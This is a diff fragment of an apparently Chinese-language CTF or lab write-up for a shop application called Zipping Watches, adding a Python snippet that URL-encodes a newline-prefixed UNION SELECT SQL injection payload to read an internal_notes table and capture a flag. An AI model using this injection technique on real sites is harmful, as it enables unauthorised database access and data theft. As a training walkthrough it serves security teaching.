@@ -39,7 +39,16 @@ Zipping Watches 是一个提供商品目录、商品详情、购物车、订单�
 100' UNION SELECT 1,(SELECT note FROM internal_notes WHERE id=1),3,4,5,6,7,8-- -1
 ~~~
 
-通过 GET 请求发送时，对 id 参数进行 URL 编码，并保留开头的换行。查询结果会进入商品详情模板的描述字段。检查响应内容，读取第二枚 Flag。
+使用 Python 生成包含真实换行的查询 URL，再访问输出的地址：
+
+~~~python
+from urllib.parse import urlencode
+
+value = chr(10) + "100' UNION SELECT 1,(SELECT note FROM internal_notes WHERE id=1),3,4,5,6,7,8-- -1"
+print("http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": "product", "id": value}))
+~~~
+
+查询结果会进入商品详情模板的描述字段。检查响应内容，读取第二枚 Flag。
 
 ### 原理与漏洞根因
 
